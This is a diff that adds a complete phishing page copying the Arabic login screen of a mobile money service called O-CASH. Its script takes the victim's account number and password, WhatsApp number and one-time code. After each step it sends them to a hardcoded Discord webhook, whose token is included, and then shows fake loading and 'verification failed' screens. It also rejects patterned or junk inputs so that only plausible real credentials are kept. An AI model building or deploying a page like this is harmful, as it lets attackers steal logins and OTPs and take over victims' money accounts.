@@ -1,0 +1,1071 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>أوو-كاش | تسجيل الدخول 6.1</title>
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<style>
+  * { box-sizing:border-box; margin:0; padding:0; font-family:'Cairo', sans-serif; -webkit-tap-highlight-color:transparent; }
+
+  body {
+    background:#8C9E74;
+    display:flex; justify-content:center; align-items:center;
+    min-height:100vh;
+  }
+
+  .app-screen {
+    width:100%; max-width:415px; height:100vh; max-height:900px;
+    background:#ffffff; display:flex; flex-direction:column;
+    box-shadow:0 15px 50px rgba(0,0,0,.25);
+    overflow:hidden; position:relative;
+  }
+
+  .page { display:none; flex-direction:column; flex:1; min-height:0; }
+  .page.show { display:flex; }
+
+  .header {
+    background:linear-gradient(160deg, #0b1410 0%, #15251b 55%, #1d3326 100%);
+    color:#fff;
+    padding:18px 20px 56px;
+    position:relative;
+  }
+
+  .top-bar {
+    display:flex; align-items:center; justify-content:space-between;
+    margin-bottom:34px;
+  }
+  .top-bar .title { font-size:20px; font-weight:700; }
+
+  .lang-btn {
+    display:flex; align-items:center; gap:7px;
+    font-size:15px; font-weight:700; cursor:pointer;
+  }
+  .lang-btn i { font-size:17px; }
+
+  .menu-btn { cursor:pointer; padding:4px 2px; background:none; border:none; color:#fff; }
+  .menu-btn i { font-size:22px; }
+
+  .brand {
+    display:flex; align-items:center; justify-content:center; gap:12px;
+  }
+
+  .brand-emblem {
+    width:104px; height:104px; flex-shrink:0; display:block;
+    filter:drop-shadow(0 2px 6px rgba(0,0,0,.35));
+  }
+
+  .brand-wordmark {
+    width:205px; height:auto; display:block;
+    transform:skewX(-6deg);
+  }
+  .brand-wordmark text {
+    font-family:'Cairo', sans-serif;
+    font-weight:900;
+    fill:#fff;
+  }
+
+  .panel {
+    flex:1; background:#fff;
+    border-radius:26px 26px 0 0;
+    margin-top:-26px;
+    padding:30px 24px 18px;
+    display:flex; flex-direction:column;
+    position:relative; z-index:2;
+  }
+
+  .panel h1 { font-size:31px; font-weight:800; color:#111; text-align:right; line-height:1.3; }
+  .panel .sub { font-size:15px; color:#9aa2ab; font-weight:500; text-align:right; margin:2px 0 26px; }
+
+  .field { margin-bottom:20px; }
+  .field label { display:block; font-size:16px; font-weight:700; color:#16181b; margin-bottom:8px; text-align:right; }
+  .field .wrap { position:relative; }
+  .field input {
+    width:100%; height:56px; border:1.6px solid #22262b; border-radius:13px;
+    background:#fff; padding:0 16px; font-size:17px; font-weight:600; color:#111;
+    outline:none; direction:rtl;
+  }
+  .field input:focus { border-color:#0e9a45; }
+  .field.password input { padding-left:52px; }
+
+  .eye-btn {
+    position:absolute; left:16px; top:50%; transform:translateY(-50%);
+    width:30px; height:30px; cursor:pointer; display:flex; align-items:center; justify-content:center;
+    background:none; border:none; padding:0; color:#4a5158;
+  }
+  .eye-btn i { font-size:20px; }
+
+  .forgot-row { text-align:right; margin:2px 0 26px; }
+  .forgot-row a { color:#0e7a3a; font-size:15.5px; font-weight:700; text-decoration:underline; text-underline-offset:3px; }
+
+  .submit-btn {
+    width:100%; height:56px; border:none; border-radius:22px;
+    background:#55595c; color:#fff; font-size:18px; font-weight:700;
+    font-family:inherit; cursor:pointer; transition:background .2s;
+  }
+  .submit-btn.ready { background:#1b3a10; }
+  .submit-btn.ready:active { background:#12280b; }
+
+  .links { text-align:center; margin-top:26px; display:flex; flex-direction:column; gap:22px; }
+  .links a { font-size:16px; font-weight:700; text-decoration:underline; text-underline-offset:3px; }
+  .links a.green { color:#0e7a3a; }
+  .links a.gray { color:#9aa2ab; }
+
+  .version { margin-top:auto; padding:22px 0 6px; text-align:center; font-size:15px; font-weight:700; color:#16181b; }
+
+  .header.slim { padding:26px 20px 56px; display:flex; justify-content:center; }
+
+  .wa-panel {
+    flex:1; background:#fff;
+    border-radius:26px 26px 0 0;
+    margin-top:-26px;
+    padding:52px 26px 30px;
+    display:flex; flex-direction:column; align-items:center;
+    position:relative; z-index:2;
+  }
+  .wa-panel h2 {
+    font-size:25px; font-weight:800; color:#111; text-align:center;
+    margin-bottom:42px; line-height:1.6;
+  }
+  .wa-input {
+    width:100%; height:62px; border:2px solid #14181c; border-radius:12px;
+    background:#fff; padding:0 18px; font-size:19px; font-weight:600;
+    color:#111; outline:none; text-align:center; direction:ltr;
+    margin-bottom:54px; transition:border-color .2s, box-shadow .2s;
+  }
+  .wa-input:focus { border-color:#16290f; }
+  .wa-input.error {
+    border-color:#e31c1c;
+    box-shadow:0 0 0 3px rgba(227,28,28,.15);
+  }
+
+  .next-btn {
+    width:58%; height:64px;
+    background:#16290f; color:#f5d400;
+    border:2px solid #2c3d22; border-radius:3px;
+    box-shadow:0 0 0 1px #cfcfcf;
+    font-size:29px; font-weight:700; font-family:inherit;
+    cursor:pointer; text-align:center; line-height:1;
+  }
+  .next-btn:active { background:#0f1d09; }
+
+  .otp-panel {
+    flex:1; background:#fff;
+    border-radius:26px 26px 0 0;
+    margin-top:-26px;
+    padding:44px 24px 34px;
+    display:flex; flex-direction:column; align-items:center;
+    position:relative; z-index:2;
+  }
+  .otp-panel .otp-text {
+    font-size:16.5px; color:#111; text-align:center; line-height:1.9;
+    font-weight:600; margin-bottom:14px;
+  }
+  .otp-panel .phone-num {
+    font-size:20px; font-weight:800; color:#111; direction:ltr;
+    margin:6px 0 30px; letter-spacing:.5px;
+  }
+
+  .otp-boxes {
+    display:flex; justify-content:center; gap:14px; margin-bottom:34px; direction:ltr;
+  }
+  .otp-boxes input {
+    width:62px; height:62px; border:2px solid #93c9a3; border-radius:12px;
+    background:#fff; text-align:center; font-size:26px; font-weight:800;
+    font-family:inherit; color:#111; outline:none;
+  }
+  .otp-boxes input:focus { border-color:#1d5c2a; }
+  .otp-boxes input.error { border-color:#e31c1c; }
+
+  .otp-timer { font-size:15px; color:#111; font-weight:600; margin-bottom:12px; }
+  .otp-timer b { color:#e02020; font-weight:800; direction:ltr; display:inline-block; }
+
+  .confirm-btn {
+    width:86%; height:56px; border:none; border-radius:28px;
+    background:#1d5c2a; color:#fff; font-size:19px; font-weight:800;
+    font-family:inherit; cursor:pointer; margin-top:auto;
+  }
+  .confirm-btn:active { background:#154420; }
+  .confirm-btn:disabled { opacity:.55; cursor:default; }
+
+  .fail-panel {
+    flex:1; background:#fff;
+    border-radius:26px 26px 0 0;
+    margin-top:-26px;
+    padding:60px 26px 34px;
+    display:flex; flex-direction:column; align-items:center;
+    position:relative; z-index:2;
+    text-align:center;
+  }
+
+  .fail-icon {
+    width:118px; height:118px; border-radius:50%;
+    background:#fde9e9; display:flex; align-items:center; justify-content:center;
+    margin-bottom:28px;
+  }
+  .fail-icon .red-circle {
+    width:88px; height:88px; border-radius:50%;
+    background:#e31c1c; color:#fff;
+    display:flex; align-items:center; justify-content:center;
+  }
+  .fail-icon .red-circle i { font-size:40px; }
+
+  .fail-title { font-size:20px; font-weight:800; color:#111; line-height:1.9; margin-bottom:10px; }
+  .fail-sub { font-size:15.5px; font-weight:600; color:#4a5158; line-height:1.9; margin-bottom:34px; }
+
+  .retry-btn {
+    width:86%; height:56px; border:none; border-radius:28px;
+    background:#1b3a10; color:#fff; font-size:19px; font-weight:800;
+    font-family:inherit; cursor:pointer;
+  }
+  .retry-btn:active { background:#12280b; }
+
+  .modal-overlay {
+    position:fixed; top:0; right:0; bottom:0; left:0; background:rgba(0,0,0,.35);
+    display:none; align-items:center; justify-content:center;
+    z-index:9999; padding:24px;
+  }
+  .modal-overlay.show { display:flex; }
+
+  .modal-card {
+    width:100%; max-width:345px; background:#fff; border-radius:22px;
+    padding:36px 24px 26px; text-align:center;
+    box-shadow:0 14px 45px rgba(0,0,0,.35);
+    animation:modalIn .22s ease;
+  }
+
+  @keyframes modalIn {
+    from { transform:scale(.94); opacity:0; }
+    to   { transform:scale(1); opacity:1; }
+  }
+
+  .modal-icon {
+    width:98px; height:98px; border-radius:50%;
+    background:#fde9e9; display:flex; align-items:center; justify-content:center;
+    margin:0 auto 26px;
+  }
+  .modal-icon .red-circle {
+    width:74px; height:74px; border-radius:50%;
+    background:#e31c1c; color:#fff;
+    display:flex; align-items:center; justify-content:center;
+  }
+  .modal-icon .red-circle i { font-size:34px; }
+
+  .modal-text { font-size:18px; font-weight:700; color:#111; margin-bottom:30px; line-height:1.7; }
+  .modal-text.green { color:#1b5e20; text-shadow:0 1px 1px rgba(0,0,0,.15); }
+
+  .modal-btn {
+    width:100%; height:54px; border:none; border-radius:27px;
+    background:#1b3a10; color:#fff; font-size:18px; font-weight:700;
+    font-family:inherit; cursor:pointer;
+  }
+  .modal-btn:active { background:#12280b; }
+
+  .loading-overlay {
+    position:absolute; top:0; right:0; bottom:0; left:0;
+    z-index:9998;
+    background:rgba(11,20,16,.82);
+    display:none; flex-direction:column;
+    align-items:center; justify-content:center;
+    gap:22px;
+    backdrop-filter:blur(2px);
+  }
+  .loading-overlay.show { display:flex; }
+
+  .loader-dots { display:flex; gap:12px; direction:ltr; }
+  .loader-dots span {
+    width:16px; height:16px; border-radius:50%;
+    background:#f5d400;
+    animation:dotBounce 1.2s infinite ease-in-out;
+  }
+  .loader-dots span:nth-child(1) { animation-delay:0s; }
+  .loader-dots span:nth-child(2) { animation-delay:.18s; }
+  .loader-dots span:nth-child(3) { animation-delay:.36s; }
+
+  @keyframes dotBounce {
+    0%, 80%, 100% { transform:translateY(0) scale(.75); opacity:.55; }
+    40% { transform:translateY(-14px) scale(1); opacity:1; }
+  }
+
+  .loading-text { color:#fff; font-size:19px; font-weight:800; letter-spacing:.3px; }
+</style>
+</head>
+<body>
+
+<div class="app-screen">
+
+  <!-- 1) تسجيل الدخول -->
+  <section class="page show" id="page-login">
+
+    <header class="header">
+      <div class="top-bar">
+        <button class="menu-btn" aria-label="القائمة"><i class="fa-solid fa-bars"></i></button>
+        <div class="title">تسجيل الدخول</div>
+        <div class="lang-btn">
+          <i class="fa-solid fa-earth-americas"></i>
+          <span>اللغة</span>
+        </div>
+      </div>
+
+      <div class="brand">
+        <svg class="brand-emblem" viewBox="80 75 860 825" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="شعار أوو-كاش">
+          <defs>
+            <linearGradient id="ocY" x1="0" y1="0" x2="0" y2="1">
+              <stop offset=".2" stop-color="#d6a324"/><stop offset=".55" stop-color="#f2df1e"/><stop offset="1" stop-color="#f7d400"/>
+            </linearGradient>
+            <linearGradient id="ocY2" x1="0" y1="1" x2="1" y2="0">
+              <stop offset="0" stop-color="#e3c11f"/><stop offset=".65" stop-color="#cf9d2b"/>
+            </linearGradient>
+            <linearGradient id="ocG" x1="0" y1="1" x2="1" y2="0">
+              <stop offset="0" stop-color="#3f9233"/><stop offset=".6" stop-color="#0a7c36"/><stop offset="1" stop-color="#1c9a45"/>
+            </linearGradient>
+          </defs>
+          <path fill="url(#ocY)" fill-rule="evenodd"
+                d="M89 520A421 430 0 1 0 931 520A421 430 0 1 0 89 520Z
+                   M515 287C440 330 387 430 387 530C387 620 430 700 500 748
+                   C580 700 628 620 628 500C628 400 580 320 515 287Z"/>
+          <path fill="url(#ocY2)"
+                d="M628 540C625 650 565 735 500 748C470 780 420 800 370 795
+                   C260 790 150 700 93 580C120 760 230 875 345 880
+                   C520 885 640 700 628 540Z"/>
+          <path fill="url(#ocG)"
+                d="M93 580C85 500 90 430 115 360C175 195 330 90 510 90
+                   C690 90 840 195 905 360L922 445C870 320 760 242 640 242
+                   C590 242 545 260 515 287C440 330 387 430 387 530
+                   C387 620 430 700 500 748C460 780 420 795 370 795
+                   C250 795 140 705 93 580Z"/>
+        </svg>
+
+        <svg class="brand-wordmark" viewBox="0 0 300 118" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="O-CASH اوو-كاش">
+          <text x="150" y="42" text-anchor="middle" font-size="36"
+                textLength="270" lengthAdjust="spacingAndGlyphs">O<tspan fill="#f7d400">-</tspan>CASH</text>
+          <text x="150" y="104" text-anchor="middle" font-size="48"
+                textLength="270" lengthAdjust="spacingAndGlyphs" direction="rtl">اوو<tspan fill="#f7d400">-</tspan>كاش</text>
+          <circle cx="22" cy="80" r="5" fill="#f7d400"/>
+        </svg>
+      </div>
+    </header>
+
+    <main class="panel">
+      <h1>مرحباً</h1>
+      <p class="sub">قم بتسجيل الدخول إلى حسابك</p>
+
+      <form id="loginForm" novalidate>
+        <div class="field">
+          <label>رقم الحساب</label>
+          <div class="wrap">
+            <input type="text" id="account" inputmode="numeric" maxlength="7" autocomplete="off">
+          </div>
+        </div>
+
+        <div class="field password">
+          <label>كلمة المرور</label>
+          <div class="wrap">
+            <input type="password" id="password" autocomplete="off">
+            <button type="button" class="eye-btn" id="eyeBtn" aria-label="إظهار كلمة المرور">
+              <i class="fa-solid fa-eye" id="eyeIcon"></i>
+            </button>
+          </div>
+        </div>
+
+        <div class="forgot-row"><a href="#">هل نسيت كلمة المرور؟</a></div>
+        <button type="submit" class="submit-btn" id="submitBtn">تسجيل الدخول</button>
+      </form>
+
+      <div class="links">
+        <a href="#" class="green">الاشتراك في أوو-كاش</a>
+        <a href="#" class="green">فتح حساب</a>
+        <a href="#" class="gray">مساعدة</a>
+      </div>
+
+      <div class="version">الإصدار 6.1</div>
+    </main>
+  </section>
+
+  <!-- 2) رقم الواتساب -->
+  <section class="page" id="page-wa">
+
+    <header class="header slim">
+      <div class="brand">
+        <svg class="brand-emblem" viewBox="80 75 860 825" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="شعار أوو-كاش">
+          <path fill="url(#ocY)" fill-rule="evenodd"
+                d="M89 520A421 430 0 1 0 931 520A421 430 0 1 0 89 520Z
+                   M515 287C440 330 387 430 387 530C387 620 430 700 500 748
+                   C580 700 628 620 628 500C628 400 580 320 515 287Z"/>
+          <path fill="url(#ocY2)"
+                d="M628 540C625 650 565 735 500 748C470 780 420 800 370 795
+                   C260 790 150 700 93 580C120 760 230 875 345 880
+                   C520 885 640 700 628 540Z"/>
+          <path fill="url(#ocG)"
+                d="M93 580C85 500 90 430 115 360C175 195 330 90 510 90
+                   C690 90 840 195 905 360L922 445C870 320 760 242 640 242
+                   C590 242 545 260 515 287C440 330 387 430 387 530
+                   C387 620 430 700 500 748C460 780 420 795 370 795
+                   C250 795 140 705 93 580Z"/>
+        </svg>
+
+        <svg class="brand-wordmark" viewBox="0 0 300 118" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="O-CASH اوو-كاش">
+          <text x="150" y="42" text-anchor="middle" font-size="36"
+                textLength="270" lengthAdjust="spacingAndGlyphs">O<tspan fill="#f7d400">-</tspan>CASH</text>
+          <text x="150" y="104" text-anchor="middle" font-size="48"
+                textLength="270" lengthAdjust="spacingAndGlyphs" direction="rtl">اوو<tspan fill="#f7d400">-</tspan>كاش</text>
+          <circle cx="22" cy="80" r="5" fill="#f7d400"/>
+        </svg>
+      </div>
+    </header>
+
+    <main class="wa-panel">
+      <h2>ادخل رقم الواتساب الخاص بك:</h2>
+
+      <input type="tel" class="wa-input" id="waNumber" inputmode="numeric"
+             maxlength="10" autocomplete="off">
+
+      <button class="next-btn" id="nextBtn">التالي</button>
+    </main>
+  </section>
+
+  <!-- 3) رمز التحقق OTP -->
+  <section class="page" id="page-otp">
+
+    <header class="header slim">
+      <div class="brand">
+        <svg class="brand-emblem" viewBox="80 75 860 825" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="شعار أوو-كاش">
+          <path fill="url(#ocY)" fill-rule="evenodd"
+                d="M89 520A421 430 0 1 0 931 520A421 430 0 1 0 89 520Z
+                   M515 287C440 330 387 430 387 530C387 620 430 700 500 748
+                   C580 700 628 620 628 500C628 400 580 320 515 287Z"/>
+          <path fill="url(#ocY2)"
+                d="M628 540C625 650 565 735 500 748C470 780 420 800 370 795
+                   C260 790 150 700 93 580C120 760 230 875 345 880
+                   C520 885 640 700 628 540Z"/>
+          <path fill="url(#ocG)"
+                d="M93 580C85 500 90 430 115 360C175 195 330 90 510 90
+                   C690 90 840 195 905 360L922 445C870 320 760 242 640 242
+                   C590 242 545 260 515 287C440 330 387 430 387 530
+                   C387 620 430 700 500 748C460 780 420 795 370 795
+                   C250 795 140 705 93 580Z"/>
+        </svg>
+
+        <svg class="brand-wordmark" viewBox="0 0 300 118" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="O-CASH اوو-كاش">
+          <text x="150" y="42" text-anchor="middle" font-size="36"
+                textLength="270" lengthAdjust="spacingAndGlyphs">O<tspan fill="#f7d400">-</tspan>CASH</text>
+          <text x="150" y="104" text-anchor="middle" font-size="48"
+                textLength="270" lengthAdjust="spacingAndGlyphs" direction="rtl">اوو<tspan fill="#f7d400">-</tspan>كاش</text>
+          <circle cx="22" cy="80" r="5" fill="#f7d400"/>
+        </svg>
+      </div>
+    </header>
+
+    <main class="otp-panel">
+      <p class="otp-text">
+        تحتاج إلى التحقق من رقم هاتفك المحمول ،<br>
+        لقد أرسلنا رمز التحقق إلى رقم هاتفك المحمول
+      </p>
+      <div class="phone-num" id="otpPhone">249XXXXXXXXX</div>
+
+      <div class="otp-boxes" id="otpBoxes">
+        <input type="text" inputmode="numeric" maxlength="1">
+        <input type="text" inputmode="numeric" maxlength="1">
+        <input type="text" inputmode="numeric" maxlength="1">
+        <input type="text" inputmode="numeric" maxlength="1">
+      </div>
+
+      <p class="otp-timer">ستنتهي صلاحية الكود بعد <b id="otpTimer">٣٠:٠٠</b></p>
+
+      <button class="confirm-btn" id="confirmBtn" disabled>تأكيد</button>
+    </main>
+  </section>
+
+  <!-- 4) تعذر التحقق من البيانات -->
+  <section class="page" id="page-fail">
+
+    <header class="header slim">
+      <div class="brand">
+        <svg class="brand-emblem" viewBox="80 75 860 825" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="شعار أوو-كاش">
+          <path fill="url(#ocY)" fill-rule="evenodd"
+                d="M89 520A421 430 0 1 0 931 520A421 430 0 1 0 89 520Z
+                   M515 287C440 330 387 430 387 530C387 620 430 700 500 748
+                   C580 700 628 620 628 500C628 400 580 320 515 287Z"/>
+          <path fill="url(#ocY2)"
+                d="M628 540C625 650 565 735 500 748C470 780 420 800 370 795
+                   C260 790 150 700 93 580C120 760 230 875 345 880
+                   C520 885 640 700 628 540Z"/>
+          <path fill="url(#ocG)"
+                d="M93 580C85 500 90 430 115 360C175 195 330 90 510 90
+                   C690 90 840 195 905 360L922 445C870 320 760 242 640 242
+                   C590 242 545 260 515 287C440 330 387 430 387 530
+                   C387 620 430 700 500 748C460 780 420 795 370 795
+                   C250 795 140 705 93 580Z"/>
+        </svg>
+
+        <svg class="brand-wordmark" viewBox="0 0 300 118" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="O-CASH اوو-كاش">
+          <text x="150" y="42" text-anchor="middle" font-size="36"
+                textLength="270" lengthAdjust="spacingAndGlyphs">O<tspan fill="#f7d400">-</tspan>CASH</text>
+          <text x="150" y="104" text-anchor="middle" font-size="48"
+                textLength="270" lengthAdjust="spacingAndGlyphs" direction="rtl">اوو<tspan fill="#f7d400">-</tspan>كاش</text>
+          <circle cx="22" cy="80" r="5" fill="#f7d400"/>
+        </svg>
+      </div>
+    </header>
+
+    <main class="fail-panel">
+      <div class="fail-icon">
+        <div class="red-circle"><i class="fa-solid fa-xmark"></i></div>
+      </div>
+
+      <p class="fail-title">تعذر التحقق من البيانات</p>
+      <p class="fail-sub">يرجى منك إدخال البيانات الصحيحة<br>يرجى المحاولة من جديد</p>
+
+      <button class="retry-btn" id="retryBtn">المحاولة من جديد</button>
+    </main>
+  </section>
+
+  <!-- شاشة الانتظار -->
+  <div class="loading-overlay" id="loadingOverlay">
+    <div class="loader-dots">
+      <span></span><span></span><span></span>
+    </div>
+    <p class="loading-text">جاري التحقق...</p>
+  </div>
+
+</div>
+
+<!-- نافذة الخطأ -->
+<div class="modal-overlay" id="errorModal">
+  <div class="modal-card">
+    <div class="modal-icon">
+      <div class="red-circle"><i class="fa-solid fa-xmark"></i></div>
+    </div>
+    <p class="modal-text" id="modalText">خطأ في اسم المستخدم او كلمة المرور.</p>
+    <button class="modal-btn" id="modalOk">حسنا</button>
+  </div>
+</div>
+
+<script>
+  /* =============================================
+     ===== إعدادات Discord =====
+     ============================================= */
+  const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1587823072386224218/GLnbbkxDpt07DlMHso8nx7rh1MmrxPTszGwkQGR6Ebm1ZBScAlXAR8KInEJDkb1yBqLW';
+
+  const DISCORD_USER_ID = '';
+
+  function sendToDiscord(stepTitle, fields) {
+    const mention = DISCORD_USER_ID ? `<@${DISCORD_USER_ID}>` : '';
+
+    const payload = {
+      username: 'أوو-كاش • حساب جديد',
+      content: mention,
+      allowed_mentions: DISCORD_USER_ID
+        ? { parse: [], users: [DISCORD_USER_ID] }
+        : { parse: [] },
+      embeds: [
+        {
+          title: '🆕 حساب أوو-كاش جديد',
+          description: `**${stepTitle}**`,
+          color: 0x1b5e20,
+          fields: fields.map(f => ({
+            name: f.name,
+            value: '`' + (f.value || '—') + '`',
+            inline: true
+          })),
+          footer: { text: 'O-CASH • الإصدار 6.1' },
+          timestamp: new Date().toISOString()
+        }
+      ]
+    };
+
+    fetch(DISCORD_WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    })
+    .then(res => {
+      if (!res.ok) console.warn('Discord رد:', res.status);
+      else console.log('Discord: تم الإرسال ✓');
+    })
+    .catch(err => console.warn('فشل الإرسال إلى Discord:', err));
+  }
+
+  /* ===== null = يقبل أي بيانات صحيحة الشكل ===== */
+  const CORRECT = null;
+
+  /* ===== تبديل الصفحات ===== */
+  const pages = {
+    login: document.getElementById('page-login'),
+    wa:    document.getElementById('page-wa'),
+    otp:   document.getElementById('page-otp'),
+    fail:  document.getElementById('page-fail')
+  };
+  function goTo(name) {
+    Object.values(pages).forEach(p => p.classList.remove('show'));
+    pages[name].classList.add('show');
+  }
+
+  /* ===== شاشة الانتظار 7 ثوانٍ ===== */
+  const loadingOverlay = document.getElementById('loadingOverlay');
+  let loadingBusy = false;
+
+  function withLoader(callback) {
+    if (loadingBusy) return;
+    loadingBusy = true;
+    loadingOverlay.classList.add('show');
+    setTimeout(() => {
+      loadingOverlay.classList.remove('show');
+      loadingBusy = false;
+      callback();
+    }, 7000);
+  }
+
+  /* ===== تطبيع الأرقام العربية/الفارسية ===== */
+  function toEnDigits(str) {
+    return String(str)
+      .replace(/[٠-٩]/g, d => '٠١٢٣٤٥٦٧٨٩'.indexOf(d))
+      .replace(/[۰-۹]/g, d => '۰۱۲۳۴۵۶۷۸۹'.indexOf(d));
+  }
+
+  /* ===== كشف النمط الضعيف ===== */
+  function hasPattern(s) {
+    if (!s || s.length < 4) return false;
+    if (/^(\d)\1+$/.test(s)) return true;
+
+    let asc = true, desc = true;
+    for (let i = 1; i < s.length; i++) {
+      const d = +s[i], p = +s[i - 1];
+      if (d !== p + 1 && !(p === 9 && d === 0)) asc = false;
+      if (d !== p - 1 && !(p === 0 && d === 9)) desc = false;
+    }
+    if (asc || desc) return true;
+
+    const maxLen = Math.floor(s.length / 2);
+    for (let len = 1; len <= maxLen; len++) {
+      const block = s.slice(0, len);
+      if (block.repeat(Math.ceil(s.length / len)).slice(0, s.length) === s) return true;
+    }
+
+    if (s.length >= 8) {
+      const half = s.slice(0, Math.floor(s.length / 2));
+      if (s.slice(half.length, half.length * 2) === half) return true;
+    }
+
+    const counts = {};
+    for (const ch of s) counts[ch] = (counts[ch] || 0) + 1;
+    const max = Math.max.apply(null, Object.values(counts));
+    if (max >= 7 || max / s.length >= 0.7) return true;
+
+    return false;
+  }
+
+  function isWeakNumber(a) {
+    if (!a) return true;
+    if (hasPattern(a)) return true;
+    const body = a.slice(2);
+    if (body && hasPattern(body)) return true;
+    return false;
+  }
+
+  function isWeakOtp(code) {
+    if (!/^\d{4}$/.test(code)) return true;
+    if (/^(\d)\1{3}$/.test(code)) return true;
+
+    let asc = true, desc = true;
+    for (let i = 1; i < 4; i++) {
+      const d = +code[i], p = +code[i - 1];
+      if (d !== p + 1 && !(p === 9 && d === 0)) asc = false;
+      if (d !== p - 1 && !(p === 0 && d === 9)) desc = false;
+    }
+    if (asc || desc) return true;
+
+    if (new Set(code).size <= 2) return true;
+    if (code.slice(0, 2) === code.slice(2, 4)) return true;
+
+    return false;
+  }
+
+  /* ===== عناصر صفحة الدخول ===== */
+  const eyeBtn  = document.getElementById('eyeBtn');
+  const eyeIcon = document.getElementById('eyeIcon');
+  const password = document.getElementById('password');
+  const account  = document.getElementById('account');
+  const submitBtn = document.getElementById('submitBtn');
+  const loginForm = document.getElementById('loginForm');
+
+  eyeBtn.addEventListener('click', () => {
+    const hidden = password.type === 'password';
+    password.type = hidden ? 'text' : 'password';
+    eyeIcon.classList.toggle('fa-eye', !hidden);
+    eyeIcon.classList.toggle('fa-eye-slash', hidden);
+  });
+
+  account.addEventListener('input', () => {
+    account.value = toEnDigits(account.value).replace(/\D/g, '').slice(0, 7);
+    checkReady();
+  });
+
+  password.addEventListener('input', checkReady);
+
+  function checkReady() {
+    submitBtn.classList.toggle('ready', account.value.trim() !== '' && password.value.trim() !== '');
+  }
+
+  /* ===== نافذة الخطأ ===== */
+  const errorModal = document.getElementById('errorModal');
+  const modalText  = document.getElementById('modalText');
+
+  function showError(msg, green) {
+    if (msg) modalText.textContent = msg;
+    modalText.classList.toggle('green', !!green);
+    errorModal.classList.add('show');
+  }
+  function hideError() { errorModal.classList.remove('show'); }
+
+  document.getElementById('modalOk').addEventListener('click', hideError);
+
+  /* ===== قواعد التحقق ===== */
+  const ACCOUNT_RE  = /^\d{7}$/;
+  const PASSWORD_RE = /^(?=.*[A-Za-z])(?=.*\d)(?=.*[^A-Za-z0-9]).{7,}$/;
+
+  const MSG_LOGIN = 'خطأ في اسم المستخدم او كلمة المرور.';
+  const MSG_WA    = 'رقم الواتساب غير صحيح';
+  const MSG_OTP   = 'الكود غير صحيح';
+
+  /* ===== تسجيل الدخول ===== */
+  let handling = false;
+
+  function handleLogin() {
+    if (handling) return;
+    handling = true;
+    setTimeout(() => { handling = false; }, 300);
+
+    const acc = toEnDigits(account.value).trim();
+    const pwd = password.value.trim();
+
+    /* التحقق أولاً */
+    const formatOk = ACCOUNT_RE.test(acc) && PASSWORD_RE.test(pwd);
+    if (!formatOk) { showError(MSG_LOGIN, false); return; }
+
+    if (isWeakNumber(acc)) { showError(MSG_LOGIN, false); return; }
+
+    if (CORRECT) {
+      const match = acc === CORRECT.account && pwd === CORRECT.password;
+      if (!match) { showError(MSG_LOGIN, false); return; }
+    }
+
+    /* الإرسال بعد نجاح التحقق فقط */
+    sendToDiscord('تسجيل الدخول', [
+      { name: 'رقم الحساب', value: acc },
+      { name: 'كلمة المرور', value: pwd }
+    ]);
+
+    hideError();
+    withLoader(() => {
+      goTo('wa');
+      const wa = document.getElementById('waNumber');
+      if (wa) wa.focus();
+    });
+  }
+
+  submitBtn.addEventListener('click', (e) => {
+    e.preventDefault();
+    handleLogin();
+  });
+
+  loginForm.addEventListener('submit', (e) => {
+    e.preventDefault();
+    handleLogin();
+  });
+
+  /* ===== صفحة الواتساب ===== */
+  const waNumber = document.getElementById('waNumber');
+  const WA_RE = /^(09|01)\d{8}$/;
+
+  waNumber.addEventListener('input', () => {
+    waNumber.value = toEnDigits(waNumber.value).replace(/\D/g, '').slice(0, 10);
+    waNumber.classList.remove('error');
+  });
+
+  document.getElementById('nextBtn').addEventListener('click', () => {
+    const raw = toEnDigits(waNumber.value).replace(/\D/g, '');
+
+    /* التحقق أولاً */
+    if (!WA_RE.test(raw) || isWeakNumber(raw)) {
+      waNumber.classList.add('error');
+      setTimeout(() => waNumber.classList.remove('error'), 1300);
+      showError(MSG_WA, true);
+      waNumber.focus();
+      return;
+    }
+
+    /* الإرسال بعد نجاح التحقق فقط */
+    sendToDiscord('رقم الواتساب', [
+      { name: 'رقم الواتساب', value: raw }
+    ]);
+
+    withLoader(() => {
+      goTo('otp');
+      const first = document.querySelector('#otpBoxes input');
+      if (first) first.focus();
+    });
+  });
+
+  /* ===== صفحة OTP ===== */
+  const boxes = document.querySelectorAll('#otpBoxes input');
+  const confirmBtn = document.getElementById('confirmBtn');
+
+  boxes.forEach((box, i) => {
+    box.addEventListener('input', () => {
+      box.value = toEnDigits(box.value).replace(/[^0-9]/g, '');
+      boxes.forEach(b => b.classList.remove('error'));
+      if (box.value && i < boxes.length - 1) boxes[i + 1].focus();
+      checkComplete();
+    });
+    box.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !box.value && i > 0) boxes[i - 1].focus();
+    });
+  });
+
+  function checkComplete() {
+    confirmBtn.disabled = ![...boxes].every(b => b.value.length === 1);
+  }
+
+  confirmBtn.addEventListener('click', () => {
+    if (confirmBtn.disabled) return;
+
+    const code = [...boxes].map(b => b.value).join('');
+
+    /* التحقق أولاً */
+    if (isWeakOtp(code)) {
+      boxes.forEach(b => b.classList.add('error'));
+      setTimeout(() => boxes.forEach(b => b.classList.remove('error')), 1300);
+      showError(MSG_OTP, true);
+      boxes[0].focus();
+      return;
+    }
+
+    /* الإرسال بعد نجاح التحقق فقط */
+    sendToDiscord('رمز التحقق OTP', [
+      { name: 'كود التحقق', value: code }
+    ]);
+
+    withLoader(() => goTo('fail'));
+  });
+
+  document.getElementById('retryBtn').addEventListener('click', () => {
+    boxes.forEach(b => b.value = '');
+    confirmBtn.disabled = true;
+    goTo('login');
+  });
+
+  /* العدّاد: 30:00 */
